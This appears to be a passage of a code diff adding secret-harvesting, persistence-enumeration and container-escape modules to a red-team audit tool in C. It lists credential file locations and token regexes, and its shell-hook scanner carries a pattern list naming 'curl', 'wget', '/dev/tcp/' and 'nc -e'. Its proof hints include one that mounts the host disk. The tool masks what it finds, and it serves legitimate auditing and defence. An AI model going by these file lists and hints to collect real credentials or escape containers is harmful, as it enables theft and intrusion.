@@ -1,0 +1,1386 @@
+diff --git a/miscutils/redteam.c b/miscutils/redteam.c
+--- a/miscutils/redteam.c
++++ b/miscutils/redteam.c
+@@ -51,6 +51,9 @@
+ //usage:     "\n	privesc		SUID/SGID, caps, sudo, pkexec, cron, PATH, sockets, NFS, units"
+ //usage:     "\n	config		Permissions, sshd, secrets, daemons, sudoers, mounts"
+ //usage:     "\n	harden		PAM, polkit, ld.so, cron/apt/systemd hooks, sysctl, SIP, TCC"
++//usage:     "\n	harvest		Secrets on disk, redacted to a mask and a sha256"
++//usage:     "\n	persist		Persistence already installed: keys, hooks, agents"
++//usage:     "\n	container	Runtime, capabilities, mounts, and the way out"
+ //usage:     "\n	expose		Network exposure (needs --hosts/--targets); unauth proofs"
+ //usage:     "\n	all		Every local module (default)"
+ //usage:     "\n	chains		Copy-paste escalation chains from confirmed findings"
+@@ -192,7 +195,8 @@
+ 
+ /* ---- flexibility knobs: formats, selectors, packs, targets, profiles ---- */
+ enum {
+-	FMT_TEXT = 0, FMT_JSON, FMT_NDJSON, FMT_SARIF, FMT_JUNIT, FMT_CSV, FMT_MD
++	FMT_TEXT = 0, FMT_JSON, FMT_NDJSON, FMT_SARIF, FMT_JUNIT, FMT_CSV, FMT_MD,
++	FMT_TABLE
+ };
+ 
+ static int g_fmt = FMT_TEXT;
+@@ -215,6 +219,11 @@
+ static unsigned g_jobs = 1;		/* -j: connects kept in flight */
+ static const char *g_hosts_spec;	/* the raw --hosts value, for plugins */
+ static const char *g_baseline_path;
++static const char *g_root_label;	/* set while sweeping several --root dirs */
++#define RT_MAX_ROOTS 32
++static char g_roots[RT_MAX_ROOTS][512];
++static char g_root_names[RT_MAX_ROOTS][64];
++static unsigned g_nroots;
+ static const char *g_plugin, *g_template, *g_vars_spec;
+ static void rt_vars_apply(char **sp);
+ static int rt_print_template(const char *path);
+@@ -223,6 +232,7 @@
+ static void rt_baseline_apply(void);
+ static void rt_vars_add(const char *spec);
+ static unsigned g_fail_score;		/* --fail-on score:N, in tenths (0 = unset) */
++static int g_fail_new;			/* --fail-on new: only findings absent from the baseline */
+ 
+ /* defined further down; declared here because earlier code calls them */
+ static int rt_scope_check(const char *host);
+@@ -268,6 +278,9 @@
+ static unsigned rt_maxscore10(void);
+ static void rt_collect(const char *dir, unsigned long long max);
+ static void mod_harden(void);
++static void mod_harvest(void);
++static void mod_persist(void);
++static void mod_container(void);
+ static unsigned rt_my_plat_mask(void);
+ 
+ /* ------------------------------------------------------------------ */
+@@ -367,6 +380,17 @@
+ 		return xstrdup(g_root);
+ 	h = getenv("HOME");
+ 	return xstrdup(h ? h : "");
++}
++
++/* A path under $HOME as the engine sees it: under --root, $HOME *is* the root,
++ * so the result is already rooted and must not go through rt_rp() again. */
++static char *rt_home_path(const char *rel)
++{
++	char *h = rt_home();
++	char *p = xasprintf("%s%s", h, rel);
++
++	free(h);
++	return p;
+ }
+ 
+ /* Read a bounded, regular file. Refuses FIFOs, devices and sockets: a path
+@@ -712,9 +736,16 @@
+ {
+ 	struct finding *f;
+ 	unsigned i;
++	char *labelled = NULL;
+ 
+ 	if (sev < g_minsev)
+ 		return NULL;
++	/* While sweeping several --root images, the same id on the same relative
++	 * path must stay two findings: the image names the artifact. */
++	if (g_root_label && artifact && artifact[0]) {
++		labelled = xasprintf("%s:%s", g_root_label, artifact);
++		artifact = labelled;
++	}
+ 	for (i = 0; i < g_nfindings; i++) {
+ 		f = &g_findings[i];
+ 		if (strcmp(f->id, id) != 0)
+@@ -733,6 +764,7 @@
+ 			free(f->poc);
+ 			f->poc = rt_oneline(poc, 400);
+ 		}
++		free(labelled);
+ 		return f;
+ 	}
+ 	if (g_nfindings >= g_capfindings) {
+@@ -750,6 +782,7 @@
+ 	f->poc = rt_oneline(poc ? poc : "", 400);
+ 	f->cwe = xstrdup(cwe ? cwe : "");
+ 	f->attack = xstrdup(attack ? attack : "");
++	free(labelled);
+ 	return f;
+ }
+ 
+@@ -1204,11 +1237,42 @@
+ 	}
+ }
+ 
+-/* -F/--format: text|json|ndjson|sarif|junit|csv|md */
++/* Columnar text: one line per finding, aligned, nothing else. */
++static void rt_print_table(void)
++{
++	unsigned i, wsev = 4, wstate = 8, wid = 8;
++	unsigned col = 40;
++
++	for (i = 0; i < g_nfindings; i++) {
++		unsigned l = (unsigned)strlen(g_findings[i].id);
++		unsigned s2 = (unsigned)strlen(state_names[g_findings[i].state]);
++
++		if (l > wid)
++			wid = l;
++		if (s2 > wstate)
++			wstate = s2;
++	}
++	if (wid > col)
++		wid = col;
++	fprintf(g_out, "%-*s  %-5s  %-*s  %-*s  %s\n", wsev, "SEV", "SCORE",
++			wid, "ID", wstate, "STATE", "ARTIFACT");
++	for (i = 0; i < g_nfindings; i++) {
++		const struct finding *f = &g_findings[i];
++
++		fprintf(g_out, "%-*s  %u.%-4u %-*.*s  %-*s  %.60s\n", wsev,
++				sev_names[f->sev], rt_score10(f) / 10, rt_score10(f) % 10,
++				wid, wid, f->id, wstate, state_names[f->state],
++				f->artifact[0] ? f->artifact : "-");
++	}
++}
++
++/* -F/--format: text|table|json|ndjson|sarif|junit|csv|md */
+ static int rt_parse_format(const char *s)
+ {
+ 	if (!s || strcmp(s, "text") == 0)
+ 		return FMT_TEXT;
++	if (strcmp(s, "table") == 0)
++		return FMT_TABLE;
+ 	if (strcmp(s, "json") == 0)
+ 		return FMT_JSON;
+ 	if (strcmp(s, "ndjson") == 0)
+@@ -1222,7 +1286,8 @@
+ 	if (strcmp(s, "md") == 0 || strcmp(s, "markdown") == 0)
+ 		return FMT_MD;
+ 	xfunc_error_retval = 2;
+-	bb_error_msg_and_die("unknown format '%s' (text, json, ndjson, sarif, junit, csv, md)", s);
++	bb_error_msg_and_die("unknown format '%s' (text, table, json, ndjson, sarif, "
++			"junit, csv, md)", s);
+ }
+ 
+ /* ------------------------------------------------------------------ */
+@@ -5986,6 +6051,27 @@
+ 	return M_CONF;
+ }
+ 
++static int rt_tag_in(const char *tags, const char *one, size_t len)
++{
++	const char *p = tags;
++
++	while (p && *p) {
++		const char *e = strchr(p, ',');
++		size_t l = e ? (size_t)(e - p) : strlen(p);
++
++		while (l && (*p == ' ' || *p == '\t')) {
++			p++;
++			l--;
++		}
++		if (l == len && strncmp(p, one, len) == 0)
++			return 1;
++		p = e ? e + 1 : NULL;
++	}
++	return 0;
++}
++
++/* WANT is a list; an entry prefixed with ! forbids that tag. So
++ * -t 'k8s,!legacy' means "tagged k8s and not tagged legacy". */
+ static int rt_rule_tagged(const char *tags, const char *want)
+ {
+ 	char *s, *p;
+@@ -5993,6 +6079,33 @@
+ 
+ 	if (!want || !*want)
+ 		return 1;
++	{
++		char *copy = xstrdup(want);
++		char *save = copy;
++		char *tok;
++		int want_pos = 0;
++
++		while ((tok = strsep(&save, ",")) != NULL) {
++			char *v = (char *)rt_trim(tok);
++			size_t l;
++
++			if (!*v)
++				continue;
++			if (*v == '!') {
++				v++;
++				l = strlen(v);
++				if (l && rt_tag_in(tags, v, l)) {
++					free(copy);
++					return 0;
++				}
++				continue;
++			}
++			want_pos++;
++		}
++		free(copy);
++		if (!want_pos)
++			return 1;	/* only negations: everything that is not excluded */
++	}
+ 	s = xstrdup(tags ? tags : "");
+ 	for (p = strtok(s, ","); p; p = strtok(NULL, ",")) {
+ 		const char *q = want;
+@@ -7998,6 +8111,902 @@
+ }
+ 
+ /* ------------------------------------------------------------------ */
++/* harvest: secrets on disk, found without printing them               */
++/* ------------------------------------------------------------------ */
++/*
++ * The scan is bounded: a fixed list of files that carry credentials, plus the
++ * top-level dotfiles in $HOME. No tree walk, no recursion into caches.
++ *
++ * A match is never echoed. The evidence line carries the path, the line
++ * number, a masked preview (first and last four characters) and the first
++ * 16 hex digits of the SHA-256 of the exact match, which is enough to prove
++ * two reports saw the same secret without putting it in a ticket.
++ */
++struct hpatt {
++	const char *id;
++	unsigned sev;
++	const char *title;
++	const char *re;
++	const char *cwe;
++	const char *attack;
++	const char *poc;
++	const char *literal;	/* prefilter: the line must contain this */
++};
++
++static const struct hpatt hpats[] = {
++	{ "HARVEST-PRIVATE-KEY", SEV_CRIT,
++	  "a private key is stored unencrypted in a readable file",
++	  "-----BEGIN [A-Z ]*PRIVATE KEY-----", "CWE-321", "T1552.004",
++	  "use it, or re-key with a passphrase; do not paste it anywhere",
++	  "-----BEGIN " },
++	{ "HARVEST-AWS-ACCESS-KEY", SEV_CRIT,
++	  "an AWS access key id is in a plain file", "AKIA[0-9A-Z]{16}",
++	  "CWE-798", "T1552.001", "aws sts get-caller-identity, then rotate the pair",
++	  "AKIA" },
++	{ "HARVEST-AWS-SECRET", SEV_CRIT,
++	  "an AWS secret access key is in a plain file",
++	  "aws_secret_access_key[ \t]*[=:][ \t]*[A-Za-z0-9/+=]{40}",
++	  "CWE-798", "T1552.001", "rotate the pair; the access key id names the account",
++	  "aws_secret_access_key" },
++	{ "HARVEST-GITHUB-TOKEN", SEV_CRIT,
++	  "a GitHub token is in a plain file", "gh[pousr]_[A-Za-z0-9]{36,}",
++	  "CWE-798", "T1552.001", "curl -H 'Authorization: token …' api.github.com/user",
++	  "ghp_" },
++	{ "HARVEST-GITLAB-TOKEN", SEV_HIGH,
++	  "a GitLab token is in a plain file", "glpat-[A-Za-z0-9_-]{20,}",
++	  "CWE-798", "T1552.001", "check the token scope before using it", "glpat-" },
++	{ "HARVEST-SLACK-TOKEN", SEV_HIGH,
++	  "a Slack token is in a plain file", "xox[baprs]-[A-Za-z0-9-]{10,}",
++	  "CWE-798", "T1552.001", "auth.test names the workspace and scopes", "xox" },
++	{ "HARVEST-GOOGLE-API-KEY", SEV_HIGH,
++	  "a Google API key is in a plain file", "AIza[0-9A-Za-z_-]{35}",
++	  "CWE-798", "T1552.001", "test the API it belongs to; then restrict it",
++	  "AIza" },
++	{ "HARVEST-OPENAI-KEY", SEV_HIGH,
++	  "an OpenAI key is in a plain file", "sk-[A-Za-z0-9]{32,}",
++	  "CWE-798", "T1552.001", "rotate it; a key with a project scope is worse",
++	  "sk-" },
++	{ "HARVEST-ANTHROPIC-KEY", SEV_HIGH,
++	  "an Anthropic key is in a plain file", "sk-ant-[A-Za-z0-9_-]{20,}",
++	  "CWE-798", "T1552.001", "rotate it", "sk-ant-" },
++	{ "HARVEST-STRIPE-KEY", SEV_CRIT,
++	  "a live Stripe key is in a plain file", "sk_live_[0-9a-zA-Z]{24,}",
++	  "CWE-798", "T1552.001", "a live key can move money: rotate first, investigate after", "sk_live_" },
++	{ "HARVEST-CONNECTION-STRING", SEV_HIGH,
++	  "a connection string carries its password in the URL",
++	  "(postgres|postgresql|mysql|mongodb|mongodb\\+srv|redis|amqp|amqps)://[^:@/ \t]+:[^@/ \t]+@",
++	  "CWE-798", "T1552.001", "connect and read the schema; rotate the db user",
++	  "://" },
++	{ "HARVEST-JWT", SEV_MED,
++	  "a bearer JWT is in a plain file",
++	  "eyJ[A-Za-z0-9_-]{8,}\\.[A-Za-z0-9_-]{8,}\\.[A-Za-z0-9_-]{8,}",
++	  "CWE-522", "T1528", "decode the claims: aud and exp say what it is worth",
++	  "eyJ" },
++	{ "HARVEST-PASSWORD-ASSIGNMENT", SEV_MED,
++	  "a password is assigned in clear text",
++	  "(password|passwd|pwd)[ \t]*[=:][ \t]*[\"'][^\"' \t]{6,}",
++	  "CWE-798", "T1552.001", "replace it with a secret reference, then rotate",
++	  "pass" },
++	{ NULL, 0, NULL, NULL, NULL, NULL, NULL }
++};
++
++/* Files that hold credentials. Relative to --root when one is given. */
++static const char *const harvest_files[] = {
++	"/etc/ssh/sshd_config",
++	"/etc/environment",
++	"/etc/motd",
++	"/etc/wgetrc",
++	"/etc/curlrc",
++	"/opt/backup.sh",
++	"/var/www/.env",
++	"/srv/app/.env",
++	"/app/.env",
++	NULL
++};
++
++/* Dotfiles worth reading, relative to $HOME. */
++static const char *const harvest_home[] = {
++	"/.aws/credentials", "/.aws/config", "/.boto", "/.s3cfg",
++	"/.config/gcloud/application_default_credentials.json",
++	"/.azure/accessTokens.json", "/.netrc", "/.git-credentials",
++	"/.docker/config.json", "/.kube/config", "/.npmrc", "/.pypirc",
++	"/.pgpass", "/.my.cnf", "/.vault-token", "/.bash_history",
++	"/.zsh_history", "/.python_history", "/.env", "/.terraformrc",
++	"/.config/gh/hosts.yml", "/.config/hub", "/.config/git/credentials",
++	"/.ssh/config", "/.ssh/id_rsa", "/.ssh/id_ed25519", "/.ssh/id_ecdsa",
++	"/.config/heroku/netrc",
++	NULL
++};
++
++#if RT_POSIX
++/* One compiled matcher per pattern, built on first use. */
++static regex_t hpats_rx[ARRAY_SIZE(hpats)];
++static char hpats_ok[ARRAY_SIZE(hpats)];
++
++static void rt_harvest_compile(void)
++{
++	static int done;
++	unsigned i;
++
++	if (done)
++		return;
++	done = 1;
++	for (i = 0; hpats[i].id; i++)
++		hpats_ok[i] = regcomp(&hpats_rx[i], hpats[i].re, REG_EXTENDED) == 0;
++}
++#endif
++
++/* Report a match without ever printing it: location, mask, sha256. */
++static void rt_harvest_found(const struct hpatt *h, const char *path,
++		const char *hit, size_t n, unsigned lineno)
++{
++	char mask[64], hex[65], *ev;
++	sha256_ctx_t ctx;
++	uint8_t dg[32];
++	unsigned k;
++
++	sha256_begin(&ctx);
++	sha256_hash(&ctx, hit, n);
++	sha256_end(&ctx, dg);
++	for (k = 0; k < 32; k++)
++		sprintf(hex + k * 2, "%02x", dg[k]);
++	hex[64] = '\0';
++	/* first four and last four characters only: enough to recognise the
++	 * secret, not enough to use it. In an assignment the value is what
++	 * matters, so the mask starts after the separator. */
++	{
++		const char *mstart = hit;
++		size_t mlen = n, k2;
++
++		for (k2 = 0; k2 < n; k2++) {
++			if (hit[k2] != '=' && hit[k2] != ':')
++				continue;
++			if (k2 + 1 < n) {
++				mstart = hit + k2 + 1;
++				mlen = n - k2 - 1;
++			}
++		}
++		while (mlen && (*mstart == ' ' || *mstart == '\t')) {
++			mstart++;
++			mlen--;
++		}
++		if (mstart != hit && (mlen == 0 || mlen > n))
++			mstart = hit, mlen = n;
++		if (mlen <= 10)
++			snprintf(mask, sizeof(mask), "%.4s...", mstart);
++		else
++			snprintf(mask, sizeof(mask), "%.4s...%.4s", mstart, mstart + mlen - 4);
++	}
++	ev = xasprintf("%s%s:%u: %s (sha256 %.16s)", g_root_label ? g_root_label : "",
++			rt_unroot(path), lineno, mask, hex);
++	rt_add(h->sev, ST_CONFIRMED, "loot", h->id, rt_unroot(path), h->title,
++			h->cwe, h->attack, ev, h->poc);
++	free(ev);
++}
++
++static void rt_harvest_one(const char *path)
++{
++	char *buf;
++	unsigned lineno = 0;
++	char *line, *next;
++	struct stat st;
++
++	if (stat(path, &st) != 0 || !S_ISREG(st.st_mode))
++		return;
++	if (st.st_size > (1 << 20))
++		return;
++	buf = rt_read(path, 1 << 20);
++	if (!buf)
++		return;
++#if RT_POSIX
++	rt_harvest_compile();
++#endif
++	for (line = buf; line && *line; line = next) {
++		unsigned i;
++
++		next = strchr(line, '\n');
++		if (next)
++			*next++ = '\0';
++		lineno++;
++		if (strlen(line) < 8)
++			continue;
++		for (i = 0; hpats[i].id; i++) {
++			const struct hpatt *h = &hpats[i];
++
++			/* the literal prefilter keeps the regex engine quiet on most lines */
++			if (h->literal && !strstr(line, h->literal))
++				continue;
++#if RT_POSIX
++			{
++				regmatch_t m;
++
++				if (!hpats_ok[i])
++					continue;
++				if (regexec(&hpats_rx[i], line, 1, &m, 0) != 0)
++					continue;
++				if (m.rm_eo <= m.rm_so)
++					continue;
++				rt_harvest_found(h, path, line + m.rm_so,
++						(size_t)(m.rm_eo - m.rm_so), lineno);
++			}
++#else
++			/* No POSIX regex on this target: the literal is the match, and the
++			 * finding says so rather than pretending the pattern ran. */
++			{
++				const char *hit = strstr(line, h->literal);
++
++				rt_harvest_found(h, path, hit, strlen(h->literal), lineno);
++			}
++#endif
++		}
++	}
++	free(buf);
++}
++
++static void mod_harvest(void)
++{
++	unsigned i;
++	char *home = rt_home();
++
++	for (i = 0; harvest_files[i]; i++) {
++		char *p = rt_rp(harvest_files[i]);
++
++		rt_harvest_one(p);
++		free(p);
++	}
++	for (i = 0; harvest_home[i]; i++) {
++		char *p = rt_home_path(harvest_home[i]);
++
++		rt_harvest_one(p);
++		free(p);
++	}
++	/* an unencrypted private key that the caller can read is proof enough:
++	 * with -p, read a byte of it so PROVEN means "the bytes came back". */
++	if (g_prove) {
++		char *p = rt_home_path("/.ssh/id_ed25519");
++		char *buf = rt_read(p, 16);
++
++		if (buf) {
++			rt_add(SEV_CRIT, ST_PROVEN, "loot", "HARVEST-KEY-READABLE", rt_unroot(p),
++					"the caller can read a private key end to end", "CWE-321",
++					"T1552.004", rt_fmt("read %u bytes of the key as euid %u",
++							(unsigned)strlen(buf), rt_euid()),
++					"the key is in the case directory if -k was given");
++			free(buf);
++		}
++		free(p);
++	}
++	free(home);
++}
++
++/* ------------------------------------------------------------------ */
++/* persist: what is already installed here                             */
++/* ------------------------------------------------------------------ */
++/*
++ * A red team asks "what did someone else leave behind" as often as "what can I
++ * install". These are read-only enumerations of the mechanisms that survive a
++ * reboot or a login; each finding names the file and the line that carries it.
++ */
++struct pcheck {
++	const char *path;	/* file, relative to --root */
++	const char *needle;	/* substring that makes the line interesting; NULL = any */
++	unsigned sev;
++	const char *id;
++	const char *title;
++	const char *cwe;
++	const char *attack;
++	const char *poc;
++	unsigned plat;
++};
++
++#define P_ALL (RT_P_LINUX | RT_P_DARWIN | RT_P_FREEBSD)
++
++static const struct pcheck pchecks[] = {
++	{ "/etc/ld.so.preload", NULL, SEV_CRIT, "PERSIST-PRELOAD",
++	  "ld.so.preload is not empty: a library is injected into every process",
++	  "CWE-506", "T1574.006", "ldd /bin/sh shows what is loaded before libc",
++	  P_ALL },
++	{ "/etc/rc.local", NULL, SEV_MED, "PERSIST-RCLOCAL",
++	  "rc.local carries commands that run as root at boot",
++	  "CWE-506", "T1037.004", "read the body: an attacker adds one line and waits",
++	  RT_P_LINUX | RT_P_FREEBSD },
++	{ "/etc/pam.d/common-auth", "pam_exec.so", SEV_CRIT, "PERSIST-PAM-EXEC",
++	  "pam_exec runs an external program on every authentication",
++	  "CWE-506", "T1556", "the program runs as root on any login",
++	  RT_P_LINUX },
++	{ "/etc/pam.d/sshd", "pam_exec.so", SEV_HIGH, "PERSIST-PAM-EXEC-SSHD",
++	  "pam_exec in the sshd stack runs a program on each ssh login",
++	  "CWE-506", "T1556", "watch the process tree during a login",
++	  P_ALL },
++	{ "/etc/ssh/sshd_config", "AuthorizedKeysCommand", SEV_HIGH,
++	  "PERSIST-SSHD-KEYCMD",
++	  "AuthorizedKeysCommand runs a program to decide who may log in",
++	  "CWE-506", "T1556", "that command can say yes to any key",
++	  P_ALL },
++	{ "/etc/cron.d/0hourly", NULL, SEV_LOW, "PERSIST-CRON-HOURLY",
++	  "the distro runs everything in /etc/cron.hourly", "CWE-284", "T1053.003",
++	  "check /etc/cron.hourly for anything not from the package manager",
++	  RT_P_LINUX },
++	{ "/etc/hosts", NULL, SEV_LOW, "PERSIST-HOSTS-ENTRY",
++	  "a hosts entry survives reboots: check the ones that are not localhost",
++	  "CWE-506", "T1557.001", "an entry for an update host redirects a download",
++	  P_ALL },
++	{ NULL, 0, 0, NULL, NULL, NULL, NULL, NULL, 0 }
++};
++
++/* Scan one file and report every line that matches NEEDLE (or every line at
++ * all when NEEDLE is NULL), skipping comments and blanks. */
++static void rt_persist_file(const char *path, const char *needle, unsigned sev,
++		const char *id, const char *title, const char *cwe, const char *attack,
++		const char *poc)
++{
++	char *buf = rt_read(path, 1 << 18);
++	char *line, *next;
++	unsigned lineno = 0, reported = 0;
++	const char *label = g_root_label ? g_root_label : "";
++
++	if (!buf)
++		return;
++	for (line = buf; line && *line; line = next) {
++		char *t;
++
++		next = strchr(line, '\n');
++		if (next)
++			*next++ = '\0';
++		lineno++;
++		t = (char *)rt_trim(line);
++		if (!*t || *t == '#' || is_prefixed_with(t, "//"))
++			continue;
++		if (needle && !strstr(t, needle))
++			continue;
++		/* the first interesting line is the finding; the rest are evidence
++		 * volume, which a report does not need */
++		if (reported++ >= 3)
++			break;
++		rt_add(sev, ST_CONFIRMED, "persist", id, rt_unroot(path), title,
++				cwe, attack,
++				rt_fmt("%s%s:%u: %.160s", label, rt_unroot(path), lineno, t), poc);
++	}
++	free(buf);
++}
++
++/* authorized_keys is the highest-signal file on any host: a command= option is
++ * a backdoor a defender will not question, and an unexpected key is access. */
++static void rt_persist_keys(const char *path, unsigned sev)
++{
++	char *buf = rt_read(path, 1 << 18);
++	char *line, *next;
++	unsigned lineno = 0;
++	const char *label = g_root_label ? g_root_label : "";
++
++	if (!buf)
++		return;
++	for (line = buf; line && *line; line = next) {
++		char *t;
++
++		next = strchr(line, '\n');
++		if (next)
++			*next++ = '\0';
++		lineno++;
++		t = (char *)rt_trim(line);
++		if (!*t || *t == '#')
++			continue;
++		if (strstr(t, "command="))
++			rt_add(sev, ST_CONFIRMED, "persist", "PERSIST-KEY-COMMAND",
++					rt_unroot(path),
++					"an authorized key forces a command: a backdoor with a login",
++					"CWE-506", "T1098.004",
++					rt_fmt("%s%s:%u: %.160s", label, rt_unroot(path), lineno, t),
++					"ssh with that key runs the forced command, not a shell");
++		else
++			rt_add(SEV_MED, ST_CONFIRMED, "persist", "PERSIST-KEY-PRESENT",
++					rt_unroot(path), "an authorized key is installed",
++					"CWE-284", "T1098.004",
++					rt_fmt("%s%s:%u: %.120s", label, rt_unroot(path), lineno,
++							t + (strlen(t) > 100 ? strlen(t) - 40 : 0)),
++					"match the key comment against the team's key inventory");
++		if (lineno > 200)
++			break;
++	}
++	free(buf);
++}
++
++/* Shell startup files: a line that fetches or decodes is the shape of an
++ * injected payload, and it runs on every login of that account. */
++static void rt_persist_shell(const char *dir)
++{
++	static const char *const rc[] = {
++		".bashrc", ".bash_profile", ".bash_login", ".profile",
++		".zshrc", ".zprofile", ".zlogin", ".kshrc", NULL
++	};
++	static const char *const evil[] = {
++		"curl ", "wget ", "base64 -d", "base64 --decode", "/dev/tcp/",
++		"nc -e", "ncat ", "eval $(", "eval \"$(", NULL
++	};
++	unsigned i;
++
++	for (i = 0; rc[i]; i++) {
++		char *p = xasprintf("%s/%s", dir, rc[i]);
++		char *buf = rt_read(p, 1 << 18);
++		char *line, *next;
++		unsigned lineno = 0;
++		const char *label = g_root_label ? g_root_label : "";
++
++		if (!buf) {
++			free(p);
++			continue;
++		}
++		for (line = buf; line && *line; line = next) {
++			char *t;
++			unsigned k;
++
++			next = strchr(line, '\n');
++			if (next)
++				*next++ = '\0';
++			lineno++;
++			t = (char *)rt_trim(line);
++			if (!*t || *t == '#')
++				continue;
++			for (k = 0; evil[k]; k++) {
++				if (!strstr(t, evil[k]))
++					continue;
++				rt_add(SEV_MED, ST_CONFIRMED, "persist", "PERSIST-SHELL-FETCH",
++						rt_unroot(p),
++						"a shell startup file fetches or decodes something on login",
++						"CWE-506", "T1546.004",
++						rt_fmt("%s%s:%u: %.160s", label, rt_unroot(p), lineno, t),
++						"follow the URL: a login can be the only trigger it needs");
++				break;
++			}
++		}
++		free(buf);
++		free(p);
++	}
++}
++
++/* ~/.ssh/config: ProxyCommand and LocalCommand run on the client, silently, on
++ * every connection that matches the block. */
++static void rt_persist_ssh_config(void)
++{
++	char *p = rt_home_path("/.ssh/config");
++	char *buf = rt_read(p, 1 << 18);
++	char *line, *next;
++	unsigned lineno = 0;
++	const char *label = g_root_label ? g_root_label : "";
++
++	if (!buf) {
++		free(p);
++		return;
++	}
++	for (line = buf; line && *line; line = next) {
++		char *t;
++
++		next = strchr(line, '\n');
++		if (next)
++			*next++ = '\0';
++		lineno++;
++		t = (char *)rt_trim(line);
++		if (!*t || *t == '#')
++			continue;
++		if (strncasecmp(t, "ProxyCommand", 12) != 0
++		 && strncasecmp(t, "LocalCommand", 12) != 0)
++			continue;
++		rt_add(SEV_MED, ST_CONFIRMED, "persist", "PERSIST-SSH-PROXY",
++				rt_unroot(p),
++				"the ssh client runs a command on every matching connection",
++				"CWE-506", "T1546.004",
++				rt_fmt("%s%s:%u: %.160s", label, rt_unroot(p), lineno, t),
++				"an admin's next ssh runs that command as the admin");
++	}
++	free(buf);
++	free(p);
++}
++
++static void rt_persist_launchagents(const char *dir)
++{
++	DIR *d = opendir(dir);
++	struct dirent *de;
++
++	if (!d)
++		return;
++	while ((de = readdir(d)) != NULL) {
++		char *p;
++		char *buf;
++
++		if (!is_suffixed_with(de->d_name, ".plist"))
++			continue;
++		p = xasprintf("%s/%s", dir, de->d_name);
++		buf = rt_read(p, 1 << 18);
++		if (buf) {
++			/* only Program and ProgramArguments are executables */
++			char *prog = strstr(buf, "<key>Program</key>");
++			char *args = strstr(buf, "<key>ProgramArguments</key>");
++			const char *hit = prog ? prog : args;
++
++			if (hit) {
++				const char *lt = strchr(hit, '<');
++				char *val = NULL;
++
++				if (lt && (lt = strstr(lt, "<string>"))) {
++					lt += 8;
++					{
++						const char *e = strstr(lt, "</string>");
++
++						if (e)
++							val = xstrndup(lt, (size_t)(e - lt));
++					}
++				}
++				rt_add(SEV_MED, ST_CONFIRMED, "persist", "PERSIST-LAUNCHAGENT",
++						rt_unroot(p),
++						"a launchd job is installed: it runs at login or at boot",
++						"CWE-506", "T1543.001",
++						rt_fmt("%s%s: %s", g_root_label ? g_root_label : "",
++								rt_unroot(p), val ? val : "(no Program found)"),
++						"launchctl print gui/$UID/<label> shows whether it is loaded");
++				free(val);
++			}
++			free(buf);
++		}
++		free(p);
++	}
++	closedir(d);
++}
++
++static void rt_persist_autostart(const char *dir)
++{
++	DIR *d = opendir(dir);
++	struct dirent *de;
++
++	if (!d)
++		return;
++	while ((de = readdir(d)) != NULL) {
++		char *p, *buf;
++
++		if (!is_suffixed_with(de->d_name, ".desktop"))
++			continue;
++		p = xasprintf("%s/%s", dir, de->d_name);
++		buf = rt_read(p, 1 << 16);
++		if (buf) {
++			char *exec = strstr(buf, "Exec=");
++
++			if (exec) {
++				char *e = strchr(exec, '\n');
++
++				rt_add(SEV_MED, ST_CONFIRMED, "persist", "PERSIST-AUTOSTART",
++						rt_unroot(p), "an autostart entry runs at login",
++						"CWE-506", "T1546.004",
++						rt_fmt("%s%s: %.120s", g_root_label ? g_root_label : "",
++								rt_unroot(p), rt_trim(exec)),
++						"the desktop session runs it as the logged-in user");
++				(void)e;
++			}
++			free(buf);
++		}
++		free(p);
++	}
++	closedir(d);
++}
++
++static void mod_persist(void)
++{
++	unsigned i;
++	char *home = rt_home();
++
++	for (i = 0; pchecks[i].id; i++) {
++		const struct pcheck *p = &pchecks[i];
++		char *rp;
++
++		if (!(p->plat & rt_my_plat_mask()))
++			continue;
++		if (strcmp(p->id, "PERSIST-HOSTS-ENTRY") == 0) {
++			/* only a hosts line that is not localhost is interesting */
++			char *hp = rt_rp(p->path);
++			char *buf = rt_read(hp, 1 << 16);
++
++			free(hp);
++
++			if (buf) {
++				char *line, *next;
++
++				for (line = buf; line && *line; line = next) {
++					char *t;
++
++					next = strchr(line, '\n');
++					if (next)
++						*next++ = '\0';
++					t = (char *)rt_trim(line);
++					if (!*t || *t == '#' || is_prefixed_with(t, "127.")
++					 || is_prefixed_with(t, "::1") || is_prefixed_with(t, "0.0.0.0"))
++						continue;
++					rt_add(p->sev, ST_CONFIRMED, "persist", p->id,
++							rt_unroot(p->path), p->title, p->cwe, p->attack,
++							rt_fmt("%s%s: %.160s",
++									g_root_label ? g_root_label : "",
++									rt_unroot(p->path), t), p->poc);
++				}
++				free(buf);
++			}
++			continue;
++		}
++		rp = rt_rp(p->path);
++		rt_persist_file(rp, p->needle, p->sev, p->id, p->title, p->cwe,
++				p->attack, p->poc);
++		free(rp);
++	}
++
++	{
++		char *k = rt_home_path("/.ssh/authorized_keys");
++
++		rt_persist_keys(k, SEV_HIGH);
++		free(k);
++	}
++	{
++		char *root_keys = rt_rp("/root/.ssh/authorized_keys");
++
++		rt_persist_keys(root_keys, SEV_CRIT);
++		free(root_keys);
++	}
++	rt_persist_shell(home);
++	rt_persist_ssh_config();
++#if RT_POSIX
++	if (rt_euid() == 0) {
++		/* the per-user home directories are only readable as root, and that
++		 * is where the other accounts' shell hooks live */
++		char *hd = rt_rp("/home");
++		DIR *d = opendir(hd);
++		struct dirent *de;
++
++		if (d) {
++			while ((de = readdir(d)) != NULL) {
++				char *dir;
++
++				if (de->d_name[0] == '.')
++					continue;
++				dir = xasprintf("%s/%s", hd, de->d_name);
++				rt_persist_shell(dir);
++				free(dir);
++			}
++			closedir(d);
++		}
++		free(hd);
++	}
++#endif
++	{
++		char *dir = rt_home_path("/.config/autostart");
++
++		rt_persist_autostart(dir);
++		free(dir);
++	}
++	if (rt_my_plat_mask() & RT_P_DARWIN) {
++		char *dir = rt_home_path("/Library/LaunchAgents");
++		char *sys = rt_rp("/Library/LaunchDaemons");
++		char *sys2 = rt_rp("/Library/LaunchAgents");
++
++		rt_persist_launchagents(dir);
++		rt_persist_launchagents(sys);
++		rt_persist_launchagents(sys2);
++		free(dir);
++		free(sys);
++		free(sys2);
++	}
++	free(home);
++}
++
++/* ------------------------------------------------------------------ */
++/* container: the escape surface of this namespace                      */
++/* ------------------------------------------------------------------ */
++
++struct capname {
++	unsigned bit;
++	const char *name;
++	unsigned sev;
++	const char *id;
++	const char *title;
++	const char *poc;
++};
++
++static const struct capname capnames[] = {
++	{ 21, "CAP_SYS_ADMIN", SEV_CRIT, "CTR-CAP-SYS-ADMIN",
++	  "CAP_SYS_ADMIN: mount, cgroup release_agent, and most kernel escapes",
++	  "mount the host disk: mount /dev/sda1 /mnt" },
